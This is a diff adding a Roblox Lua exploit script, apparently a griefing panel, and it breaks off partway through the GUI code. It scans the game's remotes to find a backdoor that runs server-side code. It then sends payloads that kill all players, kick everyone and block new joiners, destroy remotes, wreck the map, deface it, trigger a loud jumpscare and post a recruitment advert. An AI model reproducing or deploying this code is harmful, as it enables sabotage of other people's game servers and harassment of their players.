@@ -1,0 +1,1762 @@
+local plrs = game:GetService("Players")
+local tws = game:GetService("TweenService")
+local rns = game:GetService("RunService")
+local uis = game:GetService("UserInputService")
+local gsv = game:GetService("GuiService")
+
+local plr = plrs.LocalPlayer
+if not plr then return end
+local pgui = plr:WaitForChild("PlayerGui")
+
+local PLANET_IMG = "rbxassetid://118418718092398"
+local MINI_IMG = "rbxassetid://95103696779247"
+
+local DECAL_SKY_ID = "rbxassetid://118418718092398"
+local JUMPSCARE_IMG_ID = "rbxassetid://118418718092398"
+local JUMPSCARE_SOUND_ID = "rbxassetid://6129291390"
+
+local HINT_1_TEXT = "TEAM LUA HACK THIS GAME JOIN TODAY ||DISC INVITE.gg/CNgkse8Dag ||"
+local HINT_2_TEXT = "Team J00pbkidd join today || DISCORD INVITE.gg/CNgkse8Dag ||"
+local MESSAGE_TEXT = "TEAM LUA HACK THIS GAME JOIN TODAY||DISC INVITE.gg/CNgkse8Dag ||"
+
+local COOL_THEME_NAME = "g00byd0lan theme"
+local COOL_THEME_SOUND_ID = "rbxassetid://1847661783"
+
+local KOOPKIDD_THEME_NAME = "k00pkidd theme"
+local KOOPKIDD_THEME_SOUND_ID = "rbxassetid://1839246711"
+
+local EXTENSION_BASE_ID = "rbxassetid://118418718092398"
+local SHUTDOWN_MSG = "TEAM LUA SHUTDOWN THIS SERVER"
+
+local old = pgui:FindFirstChild("LuaGrid_V1")
+if old then old:Destroy() end
+
+--======================================================================
+-- ESCANEO SILENCIOSO (SIN MOSTRAR TITULOS NI ESTADOS)
+--======================================================================
+local alphabet = {
+	"a","b","c","d","e","f","g","h","i","j","k","l","m",
+	"n","o","p","q","r","s","t","u","v","w","x","y","z"
+}
+
+local function generateName(length)
+	local text = ""
+	for _ = 1, length do
+		text ..= alphabet[math.random(1, #alphabet)]
+	end
+	return text
+end
+
+local scannedRemote = nil
+local scanningNow = false
+
+local function esRemoteValido(rem)
+	if not rem or not rem.Parent then return false end
+	if not (rem:IsA("RemoteEvent") or rem:IsA("RemoteFunction")) then return false end
+
+	local okName, name = pcall(function() return rem.Name end)
+	if not okName or not name then return false end
+
+	local robloxReplicated = game:GetService("RobloxReplicatedStorage")
+	if robloxReplicated and rem:IsDescendantOf(robloxReplicated) then return false end
+	if rem:FindFirstChild("__FUNCTION") or name == "__FUNCTION" then return false end
+	if rem.Parent and rem.Parent.Name == "DefaultChatSystemChatEvents" then return false end
+
+	return true
+end
+
+local function escanearSilencioso()
+	if scanningNow then return scannedRemote end
+	scanningNow = true
+
+	local candidates = {}
+	local found = nil
+
+	pcall(function()
+		for _, obj in ipairs(game:GetDescendants()) do
+			if esRemoteValido(obj) then
+				local probeCode = generateName(math.random(12, 22))
+				candidates[probeCode] = obj
+
+				local payload = "a=Instance.new('Model',workspace);a.Name='" .. probeCode .. "'"
+				if obj:IsA("RemoteEvent") then
+					pcall(function() obj:FireServer(payload) end)
+				elseif obj:IsA("RemoteFunction") then
+					task.spawn(function()
+						pcall(function() obj:InvokeServer(payload) end)
+					end)
+				end
+			end
+		end
+	end)
+
+	task.wait(1.2)
+
+	for probeCode, rem in pairs(candidates) do
+		local probeModel = workspace:FindFirstChild(probeCode)
+		if probeModel and esRemoteValido(rem) then
+			pcall(function() probeModel:Destroy() end)
+			found = rem
+			break
+		end
+	end
+
+	scannedRemote = found
+	scanningNow = false
+	return scannedRemote
+end
+
+local function tienePuenteActivo()
+	if scannedRemote and esRemoteValido(scannedRemote) then
+		return true
+	end
+	scannedRemote = nil
+	return false
+end
+
+local function sendRawCode(luaCode)
+	if type(luaCode) ~= "string" or luaCode:match("^%s*$") then return false end
+	if not tienePuenteActivo() then
+		escanearSilencioso()
+	end
+	if not tienePuenteActivo() then
+		return false
+	end
+
+	if scannedRemote:IsA("RemoteEvent") then
+		return pcall(function() scannedRemote:FireServer(luaCode) end)
+	elseif scannedRemote:IsA("RemoteFunction") then
+		task.spawn(function()
+			pcall(function() scannedRemote:InvokeServer(luaCode) end)
+		end)
+		return true
+	end
+
+	return false
+end
+
+local function runWithBridge(payloadCode)
+	if not tienePuenteActivo() then
+		escanearSilencioso()
+		if not tienePuenteActivo() then
+			return
+		end
+	end
+	sendRawCode(payloadCode)
+end
+
+task.spawn(function()
+	while true do
+		if not tienePuenteActivo() then
+			escanearSilencioso()
+		end
+		task.wait(2.5)
+	end
+end)
+
+local function getAutoUser()
+	if typeof(MiUsuario) == "string" and MiUsuario ~= "" then
+		return MiUsuario
+	end
+	if _G and typeof(_G.MiUsuario) == "string" and _G.MiUsuario ~= "" then
+		return _G.MiUsuario
+	end
+	return plr.Name
+end
+
+--======================================================================
+-- PAYLOADS DE FUNCIONES
+--======================================================================
+local function buildDecalPayload()
+	return [[
+pcall(function()
+	local Players = game:GetService("Players")
+	local tex = "]] .. DECAL_SKY_ID .. [["
+	local faces = {
+		Enum.NormalId.Front, Enum.NormalId.Back,
+		Enum.NormalId.Left,  Enum.NormalId.Right,
+		Enum.NormalId.Top,   Enum.NormalId.Bottom
+	}
+
+	local function isCharPart(part)
+		for _, p in ipairs(Players:GetPlayers()) do
+			if p.Character and part:IsDescendantOf(p.Character) then
+				return true
+			end
+		end
+		return false
+	end
+
+	for _, obj in ipairs(workspace:GetDescendants()) do
+		if obj:IsA("BasePart") and not isCharPart(obj) then
+			for _, ch in ipairs(obj:GetChildren()) do
+				if ch:IsA("Decal") and ch.Name == "LuaGrid_Decal" then
+					pcall(function() ch:Destroy() end)
+				end
+			end
+			for _, face in ipairs(faces) do
+				local d = Instance.new("Decal")
+				d.Name = "LuaGrid_Decal"
+				d.Texture = tex
+				d.Face = face
+				d.Parent = obj
+			end
+		end
+	end
+end)
+]]
+end
+
+local function buildSkyBoxPayload()
+	return [[
+pcall(function()
+	local Lighting = game:GetService("Lighting")
+	for _, ch in ipairs(Lighting:GetChildren()) do
+		if ch:IsA("Sky") or ch:IsA("Atmosphere") or ch:IsA("Clouds") then
+			pcall(function() ch:Destroy() end)
+		end
+	end
+
+	local sky = Instance.new("Sky")
+	sky.Name = "LuaGrid_SkyBox"
+	local id = "]] .. DECAL_SKY_ID .. [["
+	sky.SkyboxBk = id
+	sky.SkyboxDn = id
+	sky.SkyboxFt = id
+	sky.SkyboxLf = id
+	sky.SkyboxRt = id
+	sky.SkyboxUp = id
+	sky.Parent = Lighting
+end)
+]]
+end
+
+local function buildJumpscarePayload()
+	return [[
+pcall(function()
+	local Players = game:GetService("Players")
+	for _, p in ipairs(Players:GetPlayers()) do
+		local pg = p:FindFirstChild("PlayerGui")
+		if pg then
+			task.spawn(function()
+				if pg:FindFirstChild("LuaGrid_Jumpscare") then
+					pcall(function() pg.LuaGrid_Jumpscare:Destroy() end)
+				end
+
+				local sg = Instance.new("ScreenGui")
+				sg.Name = "LuaGrid_Jumpscare"
+				sg.ResetOnSpawn = false
+				sg.IgnoreGuiInset = true
+				sg.DisplayOrder = 999999
+				sg.Parent = pg
+
+				local img = Instance.new("ImageLabel")
+				img.Name = "ScareImg"
+				img.Size = UDim2.new(1, 0, 1, 0)
+				img.Position = UDim2.new(0, 0, 0, 0)
+				img.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+				img.BackgroundTransparency = 0
+				img.ImageTransparency = 0
+				img.BorderSizePixel = 0
+				img.ScaleType = Enum.ScaleType.Stretch
+				img.Image = "]] .. JUMPSCARE_IMG_ID .. [["
+				img.Parent = sg
+
+				local snd = Instance.new("Sound")
+				snd.Name = "ScareSound"
+				snd.SoundId = "]] .. JUMPSCARE_SOUND_ID .. [["
+				snd.Volume = 7
+				snd.Looped = false
+				snd.Parent = sg
+				pcall(function() snd:Play() end)
+
+				task.wait(9)
+				pcall(function()
+					snd:Stop()
+					img.ImageTransparency = 1
+					img.Visible = false
+					sg:Destroy()
+				end)
+			end)
+		end
+	end
+end)
+]]
+end
+
+local function buildHintPayload(textStr)
+	local escaped = tostring(textStr):gsub("\\", "\\\\"):gsub('"', '\\"')
+	return [[
+pcall(function()
+	for _, ch in ipairs(workspace:GetChildren()) do
+		if ch:IsA("Hint") and ch.Name == "LuaGrid_Hint" then
+			pcall(function() ch:Destroy() end)
+		end
+	end
+	local h = Instance.new("Hint")
+	h.Name = "LuaGrid_Hint"
+	h.Text = "]] .. escaped .. [["
+	h.Parent = workspace
+end)
+]]
+end
+
+local function buildMessagePayload(textStr)
+	local escaped = tostring(textStr):gsub("\\", "\\\\"):gsub('"', '\\"')
+	return [[
+pcall(function()
+	for _, ch in ipairs(workspace:GetChildren()) do
+		if ch:IsA("Message") and ch.Name == "LuaGrid_Message" then
+			pcall(function() ch:Destroy() end)
+		end
+	end
+	local m = Instance.new("Message")
+	m.Name = "LuaGrid_Message"
+	m.Text = "]] .. escaped .. [["
+	m.Parent = workspace
+end)
+]]
+end
+
+local function build666Payload()
+	return [[
+pcall(function()
+	local Lighting = game:GetService("Lighting")
+	local Players = game:GetService("Players")
+
+	Lighting.ClockTime = 0
+	Lighting.TimeOfDay = "00:00:00"
+	Lighting.Brightness = 0
+	Lighting.Ambient = Color3.fromRGB(0, 0, 0)
+	Lighting.OutdoorAmbient = Color3.fromRGB(0, 0, 0)
+	Lighting.FogColor = Color3.fromRGB(0, 0, 0)
+	Lighting.FogStart = 0
+	Lighting.FogEnd = 120
+
+	for _, p in ipairs(Players:GetPlayers()) do
+		local char = p.Character
+		if char then
+			for _, obj in ipairs(char:GetDescendants()) do
+				if obj:IsA("BasePart") then
+					if not obj:FindFirstChild("LuaGrid_666_Fire") then
+						local fire = Instance.new("Fire")
+						fire.Name = "LuaGrid_666_Fire"
+						fire.Parent = obj
+					end
+				end
+			end
+		end
+	end
+end)
+]]
+end
+
+local function buildDiscoPayload()
+	return [[
+pcall(function()
+	local Lighting = game:GetService("Lighting")
+	local TweenService = game:GetService("TweenService")
+
+	if _G.LuaGrid_DiscoLoop then
+		_G.LuaGrid_DiscoToken = (_G.LuaGrid_DiscoToken or 0) + 1
+	end
+	_G.LuaGrid_DiscoLoop = true
+	local token = (_G.LuaGrid_DiscoToken or 0) + 1
+	_G.LuaGrid_DiscoToken = token
+
+	local colors = {
+		Color3.fromRGB(255, 0, 0),
+		Color3.fromRGB(255, 127, 0),
+		Color3.fromRGB(255, 255, 0),
+		Color3.fromRGB(0, 255, 0),
+		Color3.fromRGB(0, 170, 255),
+		Color3.fromRGB(75, 0, 130),
+		Color3.fromRGB(148, 0, 211)
+	}
+
+	task.spawn(function()
+		local idx = 1
+		while _G.LuaGrid_DiscoLoop and _G.LuaGrid_DiscoToken == token do
+			local c = colors[idx]
+			idx = (idx % #colors) + 1
+
+			local info = TweenInfo.new(2, Enum.EasingStyle.Linear, Enum.EasingDirection.InOut)
+			pcall(function() TweenService:Create(Lighting, info, { Ambient = c }):Play() end)
+			pcall(function() TweenService:Create(Lighting, info, { OutdoorAmbient = c }):Play() end)
+			pcall(function() TweenService:Create(Lighting, info, { FogColor = c }):Play() end)
+
+			task.wait(2)
+		end
+	end)
+end)
+]]
+end
+
+local function buildUnAnchorPayload()
+	return [[
+pcall(function()
+	local Players = game:GetService("Players")
+	local function isCharPart(part)
+		for _, p in ipairs(Players:GetPlayers()) do
+			if p.Character and part:IsDescendantOf(p.Character) then
+				return true
+			end
+		end
+		return false
+	end
+
+	for _, obj in ipairs(workspace:GetDescendants()) do
+		if obj:IsA("BasePart") and obj.Anchored and not isCharPart(obj) then
+			pcall(function() obj.Anchored = false end)
+		end
+	end
+end)
+]]
+end
+
+local function buildKillAllPayload()
+	return [[
+pcall(function()
+	local Players = game:GetService("Players")
+	for _, p in ipairs(Players:GetPlayers()) do
+		local char = p.Character
+		if char then
+			local hum = char:FindFirstChildOfClass("Humanoid")
+			if hum then
+				pcall(function() hum.Health = 0 end)
+			end
+			pcall(function() char:BreakJoints() end)
+		end
+	end
+end)
+]]
+end
+
+local function buildBallsRainStartPayload()
+	return [[
+pcall(function()
+	_G.LuaGrid_BallsRainActive = true
+	if _G.LuaGrid_BallsRainRunning then return end
+	_G.LuaGrid_BallsRainRunning = true
+
+	local folder = workspace:FindFirstChild("LuaGrid_BallsRain")
+	if not folder then
+		folder = Instance.new("Folder")
+		folder.Name = "LuaGrid_BallsRain"
+		folder.Parent = workspace
+	end
+
+	local palette = {
+		Color3.fromRGB(255, 60, 60),
+		Color3.fromRGB(60, 255, 100),
+		Color3.fromRGB(60, 150, 255),
+		Color3.fromRGB(255, 220, 50),
+		Color3.fromRGB(220, 70, 255),
+		Color3.fromRGB(50, 240, 240)
+	}
+
+	task.spawn(function()
+		while _G.LuaGrid_BallsRainActive do
+			if folder and folder.Parent then
+				local ball = Instance.new("Part")
+				ball.Name = "RainBall"
+				ball.Shape = Enum.PartType.Ball
+				local sz = math.random(12, 24)
+				ball.Size = Vector3.new(sz, sz, sz)
+				ball.Material = Enum.Material.SmoothPlastic
+				ball.Color = palette[math.random(1, #palette)]
+				ball.Anchored = false
+				ball.CanCollide = true
+				ball.Position = Vector3.new(
+					math.random(-140, 140),
+					math.random(120, 210),
+					math.random(-140, 140)
+				)
+				ball.Parent = folder
+			end
+			task.wait(0.25)
+		end
+		_G.LuaGrid_BallsRainRunning = false
+	end)
+end)
+]]
+end
+
+local function buildBallsRainStopPayload()
+	return [[
+pcall(function()
+	_G.LuaGrid_BallsRainActive = false
+	_G.LuaGrid_BallsRainRunning = false
+	local folder = workspace:FindFirstChild("LuaGrid_BallsRain")
+	if folder then
+		pcall(function() folder:Destroy() end)
+	end
+end)
+]]
+end
+
+local function buildFaceAllPayload()
+	return [[
+pcall(function()
+	local Players = game:GetService("Players")
+	local tex = "]] .. EXTENSION_BASE_ID .. [["
+
+	local function applyFaceToChar(char)
+		if not char then return end
+		local head = char:FindFirstChild("Head")
+		if head and head:IsA("BasePart") then
+			for _, ch in ipairs(head:GetChildren()) do
+				if ch:IsA("Decal") then
+					pcall(function() ch:Destroy() end)
+				end
+			end
+			local d = Instance.new("Decal")
+			d.Name = "LuaGrid_FaceAll"
+			d.Texture = tex
+			d.Face = Enum.NormalId.Front
+			d.Parent = head
+		end
+	end
+
+	for _, p in ipairs(Players:GetPlayers()) do
+		applyFaceToChar(p.Character)
+	end
+end)
+]]
+end
+
+local function buildShutdownPayload()
+	local safeMsg = SHUTDOWN_MSG:gsub("\\", "\\\\"):gsub('"', '\\"')
+	return [[
+pcall(function()
+	local Players = game:GetService("Players")
+	local msg = "]] .. safeMsg .. [["
+
+	_G.LuaGrid_ShutdownActive = true
+	_G.LuaGrid_ShutdownBlockedNames = _G.LuaGrid_ShutdownBlockedNames or {}
+
+	local function markAndKick(plrObj)
+		if not plrObj then return end
+		local n = plrObj.Name
+		if n and n ~= "" then
+			_G.LuaGrid_ShutdownBlockedNames[n] = true
+		end
+		pcall(function()
+			plrObj:Kick(msg)
+		end)
+	end
+
+	for _, p in ipairs(Players:GetPlayers()) do
+		markAndKick(p)
+	end
+
+	if not _G.LuaGrid_ShutdownConn then
+		_G.LuaGrid_ShutdownConn = Players.PlayerAdded:Connect(function(p)
+			if _G.LuaGrid_ShutdownActive then
+				markAndKick(p)
+			end
+		end)
+	end
+end)
+]]
+end
+
+local function buildParticlesPayload()
+	return [[
+pcall(function()
+	local Players = game:GetService("Players")
+	local tex = "]] .. EXTENSION_BASE_ID .. [["
+
+	local emitterParent = workspace:FindFirstChild("LuaGrid_AllDirEmitterPart")
+	if not emitterParent then
+		emitterParent = Instance.new("Part")
+		emitterParent.Name = "LuaGrid_AllDirEmitterPart"
+		emitterParent.Anchored = true
+		emitterParent.CanCollide = false
+		emitterParent.CanTouch = false
+		emitterParent.CanQuery = false
+		emitterParent.Transparency = 1
+		emitterParent.Size = Vector3.new(1, 1, 1)
+		emitterParent.Position = Vector3.new(0, 12, 0)
+		emitterParent.Parent = workspace
+	end
+
+	for _, ch in ipairs(emitterParent:GetChildren()) do
+		if ch:IsA("ParticleEmitter") and ch.Name == "LuaGrid_50PerSec_Particles" then
+			pcall(function() ch:Destroy() end)
+		end
+	end
+
+	local pe = Instance.new("ParticleEmitter")
+	pe.Name = "LuaGrid_50PerSec_Particles"
+	pe.Texture = tex
+	pe.Rate = 50
+	pe.Lifetime = NumberRange.new(2, 4)
+	pe.Speed = NumberRange.new(18, 35)
+	pe.SpreadAngle = Vector2.new(360, 360)
+	pe.EmissionDirection = Enum.NormalId.Top
+	pe.RotSpeed = NumberRange.new(-120, 120)
+	pe.Size = NumberSequence.new({
+		NumberSequenceKeypoint.new(0, 2.5),
+		NumberSequenceKeypoint.new(1, 5.5)
+	})
+	pe.Parent = emitterParent
+
+	for _, p in ipairs(Players:GetPlayers()) do
+		local char = p.Character
+		local root = char and (char:FindFirstChild("HumanoidRootPart") or char:FindFirstChild("Head"))
+		if root and root:IsA("BasePart") then
+			for _, ch in ipairs(root:GetChildren()) do
+				if ch:IsA("ParticleEmitter") and ch.Name == "LuaGrid_PlayerAllDir_Particles" then
+					pcall(function() ch:Destroy() end)
+				end
+			end
+			local pPe = pe:Clone()
+			pPe.Name = "LuaGrid_PlayerAllDir_Particles"
+			pPe.Parent = root
+		end
+	end
+end)
+]]
+end
+
+local function buildFireAllPayload()
+	return [[
+pcall(function()
+	local Players = game:GetService("Players")
+
+	local function isCharacterPart(part)
+		for _, p in ipairs(Players:GetPlayers()) do
+			if p.Character and part:IsDescendantOf(p.Character) then
+				return true
+			end
+		end
+		return false
+	end
+
+	for _, obj in ipairs(workspace:GetDescendants()) do
+		if obj:IsA("BasePart") and not isCharacterPart(obj) then
+			if not obj:FindFirstChild("LuaGrid_FireAll") then
+				local f = Instance.new("Fire")
+				f.Name = "LuaGrid_FireAll"
+				f.Size = math.clamp(math.max(obj.Size.X, obj.Size.Z) * 0.5, 4, 24)
+				f.Heat = 15
+				f.Parent = obj
+			end
+		end
+	end
+
+	for _, p in ipairs(Players:GetPlayers()) do
+		local char = p.Character
+		if char then
+			for _, obj in ipairs(char:GetDescendants()) do
+				if obj:IsA("BasePart") and not obj:FindFirstChild("LuaGrid_FireAll_Char") then
+					local f = Instance.new("Fire")
+					f.Name = "LuaGrid_FireAll_Char"
+					f.Size = 8
+					f.Heat = 12
+					f.Parent = obj
+				end
+			end
+		end
+	end
+end)
+]]
+end
+
+local function buildEmergencyNukePayload()
+	local safeOwner = tostring(getAutoUser()):gsub("\\", "\\\\"):gsub('"', '\\"')
+	local safeHint = HINT_1_TEXT:gsub("\\", "\\\\"):gsub('"', '\\"')
+	return [[
+pcall(function()
+	local Players = game:GetService("Players")
+	local Lighting = game:GetService("Lighting")
+	local SoundService = game:GetService("SoundService")
+	local owner = "]] .. safeOwner .. [["
+	local tex = "]] .. DECAL_SKY_ID .. [["
+	local hintText = "]] .. safeHint .. [["
+	local themeId = "]] .. COOL_THEME_SOUND_ID .. [["
+	local centerPos = Vector3.new(0, 12, 0)
+
+	local keepDefault = {
+		Chat = true,
+		BubbleChat = true,
+		Freecam = true,
+		TouchGui = true
+	}
+	for _, p in ipairs(Players:GetPlayers()) do
+		if p.Name ~= owner then
+			local pg = p:FindFirstChild("PlayerGui")
+			if pg then
+				for _, guiObj in ipairs(pg:GetChildren()) do
+					if guiObj:IsA("ScreenGui") and not keepDefault[guiObj.Name] then
+						pcall(function() guiObj:Destroy() end)
+					end
+				end
+			end
+		end
+	end
+
+	for _, obj in ipairs(game:GetDescendants()) do
+		if obj:IsA("RemoteEvent") or obj:IsA("RemoteFunction") then
+			pcall(function() obj:Destroy() end)
+		end
+	end
+
+	local exp = Instance.new("Explosion")
+	exp.Name = "LuaGrid_MegaNukeExplosion"
+	exp.Position = centerPos
+	exp.BlastRadius = 250
+	exp.BlastPressure = 5000000
+	exp.DestroyJointRadiusPercent = 0.75
+	exp.Parent = workspace
+
+	local function isCharPart(part)
+		for _, p in ipairs(Players:GetPlayers()) do
+			if p.Character and part:IsDescendantOf(p.Character) then
+				return true
+			end
+		end
+		return false
+	end
+
+	local faces = {
+		Enum.NormalId.Front, Enum.NormalId.Back,
+		Enum.NormalId.Left,  Enum.NormalId.Right,
+		Enum.NormalId.Top,   Enum.NormalId.Bottom
+	}
+
+	for _, part in ipairs(workspace:GetDescendants()) do
+		if part:IsA("BasePart") and not isCharPart(part) then
+			pcall(function()
+				part.Anchored = false
+				local fromCenter = part.Position - centerPos
+				local dirOut = fromCenter.Magnitude > 0.1 and fromCenter.Unit or Vector3.new(math.random(-1, 1), 1, math.random(-1, 1)).Unit
+				local toCenterPull = (centerPos - part.Position).Unit
+				part.AssemblyLinearVelocity = (dirOut * 260) + Vector3.new(0, 220, 0) + (toCenterPull * 140)
+				part.AssemblyAngularVelocity = Vector3.new(math.random(-45, 45), math.random(-45, 45), math.random(-45, 45))
+			end)
+			for _, face in ipairs(faces) do
+				local d = Instance.new("Decal")
+				d.Name = "LuaGrid_Decal"
+				d.Texture = tex
+				d.Face = face
+				d.Parent = part
+			end
+		end
+	end
+
+	for _, p in ipairs(Players:GetPlayers()) do
+		local char = p.Character
+		local root = char and (char:FindFirstChild("HumanoidRootPart") or char:FindFirstChild("Torso") or char:FindFirstChild("UpperTorso"))
+		if root and root:IsA("BasePart") then
+			pcall(function()
+				local pullDir = (centerPos - root.Position).Unit
+				root.AssemblyLinearVelocity = (pullDir * 180) + Vector3.new(0, 140, 0)
+			end)
+		end
+	end
+
+	for _, ch in ipairs(Lighting:GetChildren()) do
+		if ch:IsA("Sky") or ch:IsA("Atmosphere") or ch:IsA("Clouds") then
+			pcall(function() ch:Destroy() end)
+		end
+	end
+	local sky = Instance.new("Sky")
+	sky.Name = "LuaGrid_SkyBox"
+	sky.SkyboxBk = tex
+	sky.SkyboxDn = tex
+	sky.SkyboxFt = tex
+	sky.SkyboxLf = tex
+	sky.SkyboxRt = tex
+	sky.SkyboxUp = tex
+	sky.Parent = Lighting
+
+	for _, ch in ipairs(workspace:GetChildren()) do
+		if ch:IsA("Hint") and ch.Name == "LuaGrid_Hint" then
+			pcall(function() ch:Destroy() end)
+		end
+	end
+	local h = Instance.new("Hint")
+	h.Name = "LuaGrid_Hint"
+	h.Text = hintText
+	h.Parent = workspace
+
+	for _, obj in ipairs(workspace:GetDescendants()) do
+		if obj:IsA("Sound") and (obj.Name == "LuaGrid_CoolTheme" or obj.Name == "LuaGrid_ThemeAudio") then
+			pcall(function() obj:Stop(); obj:Destroy() end)
+		end
+	end
+	for _, obj in ipairs(SoundService:GetDescendants()) do
+		if obj:IsA("Sound") and (obj.Name == "LuaGrid_CoolTheme" or obj.Name == "LuaGrid_ThemeAudio") then
+			pcall(function() obj:Stop(); obj:Destroy() end)
+		end
+	end
+
+	local snd = Instance.new("Sound")
+	snd.Name = "LuaGrid_CoolTheme"
+	snd.SoundId = themeId
+	snd.Volume = 10
+	snd.Pitch = 1
+	snd.Looped = true
+	snd.Parent = workspace
+
+	local dist = Instance.new("DistortionSoundEffect")
+	dist.Name = "LuaGrid_DistortMax"
+	dist.Level = 1
+	dist.Parent = snd
+
+	pcall(function() snd:Play() end)
+end)
+]]
+end
+
+local function buildThemePayload(soundId)
+	local safeSound = tostring(soundId):gsub("\\", "\\\\"):gsub('"', '\\"')
+	return [[
+pcall(function()
+	local SoundService = game:GetService("SoundService")
+	for _, obj in ipairs(workspace:GetDescendants()) do
+		if obj:IsA("Sound") and (obj.Name == "LuaGrid_CoolTheme" or obj.Name == "LuaGrid_ThemeAudio") then
+			pcall(function() obj:Stop(); obj:Destroy() end)
+		end
+	end
+	for _, obj in ipairs(SoundService:GetDescendants()) do
+		if obj:IsA("Sound") and (obj.Name == "LuaGrid_CoolTheme" or obj.Name == "LuaGrid_ThemeAudio") then
+			pcall(function() obj:Stop(); obj:Destroy() end)
+		end
+	end
+
+	local snd = Instance.new("Sound")
+	snd.Name = "LuaGrid_CoolTheme"
+	snd.SoundId = "]] .. safeSound .. [["
+	snd.Volume = 2.5
+	snd.Pitch = 1
+	snd.Looped = true
+	snd.Parent = workspace
+	pcall(function() snd:Play() end)
+end)
+]]
+end
+
+local function buildStopAllSongsPayload()
+	return [[
+pcall(function()
+	local SoundService = game:GetService("SoundService")
+	local function cleanContainer(root)
+		for _, obj in ipairs(root:GetDescendants()) do
+			if obj:IsA("Sound") then
+				pcall(function() obj:Stop(); obj:Destroy() end)
+			end
+		end
+	end
+	cleanContainer(workspace)
+	cleanContainer(SoundService)
+end)
+]]
+end
+
+local function buildPitchDeltaPayload(delta)
+	return [[
+pcall(function()
+	local SoundService = game:GetService("SoundService")
+	local step = ]] .. tostring(delta) .. [[
+	local function adjustSounds(root)
+		for _, obj in ipairs(root:GetDescendants()) do
+			if obj:IsA("Sound") then
+				pcall(function()
+					obj.Pitch = math.clamp((obj.Pitch or 1) + step, 0.15, 4)
+				end)
+			end
+		end
+	end
+	adjustSounds(workspace)
+	adjustSounds(SoundService)
+end)
+]]
+end
+
+local function buildDistortPayload()
+	return [[
+pcall(function()
+	local SoundService = game:GetService("SoundService")
+	local function applyDistortion(root)
+		for _, obj in ipairs(root:GetDescendants()) do
+			if obj:IsA("Sound") then
+				pcall(function()
+					local dist = obj:FindFirstChild("LuaGrid_Distort")
+					if not dist or not dist:IsA("DistortionSoundEffect") then
+						dist = Instance.new("DistortionSoundEffect")
+						dist.Name = "LuaGrid_Distort"
+						dist.Level = 0.25
+						dist.Parent = obj
+					else
+						dist.Level = math.clamp((dist.Level or 0.25) + 0.25, 0.1, 1)
+					end
+				end)
+			end
+		end
+	end
+	applyDistortion(workspace)
+	applyDistortion(SoundService)
+end)
+]]
+end
+
+--======================================================================
+-- INTERFAZ PRINCIPAL
+--======================================================================
+local isPC = uis.KeyboardEnabled and not uis.TouchEnabled
+
+local gui = Instance.new("ScreenGui")
+gui.Name = "LuaGrid_V1"
+gui.ResetOnSpawn = false
+gui.IgnoreGuiInset = true
+gui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+gui.DisplayOrder = 1000
+gui.Parent = pgui
+
+local panelW = isPC and 480 or 410
+local panelH = isPC and 560 or 440
+local cellW = isPC and 142 or 120
+local cellH = isPC and 46 or 42
+local pad = 8
+local rowWidth = (cellW * 3) + (pad * 2)
+
+local panel = Instance.new("Frame")
+panel.Name = "BluePanel"
+panel.Size = UDim2.new(0, panelW, 0, panelH)
+panel.Position = UDim2.new(0.5, -math.floor(panelW / 2), 0.5, -math.floor(panelH / 2))
+panel.BackgroundColor3 = Color3.fromRGB(10, 28, 72)
+panel.BorderSizePixel = 0
+panel.Active = true
+panel.Visible = false
+panel.Parent = gui
+
+local panelStroke = Instance.new("UIStroke")
+panelStroke.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+panelStroke.Color = Color3.fromRGB(255, 255, 255)
+panelStroke.Thickness = 2
+panelStroke.Parent = panel
+
+-- Arrastre del menú
+do
+	local dragging = false
+	local dragInput = nil
+	local dragStart = nil
+	local startPos = nil
+
+	panel.InputBegan:Connect(function(input)
+		if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+			dragging = true
+			dragStart = input.Position
+			startPos = panel.Position
+			input.Changed:Connect(function()
+				if input.UserInputState == Enum.UserInputState.End then
+					dragging = false
+				end
+			end)
+		end
+	end)
+
+	panel.InputChanged:Connect(function(input)
+		if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+			dragInput = input
+		end
+	end)
+
+	uis.InputChanged:Connect(function(input)
+		if input == dragInput and dragging and dragStart and startPos then
+			local delta = input.Position - dragStart
+			panel.Position = UDim2.new(
+				startPos.X.Scale,
+				startPos.X.Offset + delta.X,
+				startPos.Y.Scale,
+				startPos.Y.Offset + delta.Y
+			)
+		end
+	end)
+end
+
+-- Encabezado principal
+local header = Instance.new("Frame")
+header.Name = "Header"
+header.Size = UDim2.new(1, -20, 0, isPC and 56 or 52)
+header.Position = UDim2.new(0, 10, 0, 8)
+header.BackgroundTransparency = 1
+header.BorderSizePixel = 0
+header.Parent = panel
+
+local titleLbl = Instance.new("TextLabel")
+titleLbl.Name = "TitleLabel"
+titleLbl.Size = UDim2.new(1, 0, 0, isPC and 32 or 28)
+titleLbl.Position = UDim2.new(0, 0, 0, 0)
+titleLbl.BackgroundTransparency = 1
+titleLbl.BorderSizePixel = 0
+titleLbl.Text = "Lúa J00bp"
+titleLbl.TextColor3 = Color3.fromRGB(255, 255, 255)
+titleLbl.TextStrokeTransparency = 1
+titleLbl.TextSize = isPC and 26 or 22
+titleLbl.Font = Enum.Font.Code
+titleLbl.Parent = header
+
+local subLbl = Instance.new("TextLabel")
+subLbl.Name = "SubtitleLabel"
+subLbl.Size = UDim2.new(1, 0, 0, 20)
+subLbl.Position = UDim2.new(0, 0, 0, isPC and 32 or 28)
+subLbl.BackgroundTransparency = 1
+subLbl.BorderSizePixel = 0
+subLbl.Text = "By team J00pbkidd"
+subLbl.TextColor3 = Color3.fromRGB(220, 232, 255)
+subLbl.TextStrokeTransparency = 1
+subLbl.TextSize = isPC and 13 or 12
+subLbl.Font = Enum.Font.Code
+subLbl.Parent = header
+
+local headerTopOffset = (isPC and 56 or 52) + 12
+
+local scroll = Instance.new("ScrollingFrame")
+scroll.Name = "GridScroll"
+scroll.Size = UDim2.new(1, -20, 1, -(headerTopOffset + 10))
+scroll.Position = UDim2.new(0, 10, 0, headerTopOffset)
+scroll.BackgroundTransparency = 1
+scroll.BorderSizePixel = 0
+scroll.ScrollBarThickness = 4
+scroll.CanvasSize = UDim2.new(0, 0, 0, 0)
+scroll.Parent = panel
+
+local function styleActionButton(btn, textStr, sizeUDim2, posUDim2, parentObj)
+	btn.Size = sizeUDim2
+	btn.Position = posUDim2
+	btn.BackgroundColor3 = Color3.fromRGB(16, 44, 108)
+	btn.BorderSizePixel = 0
+	btn.Text = textStr
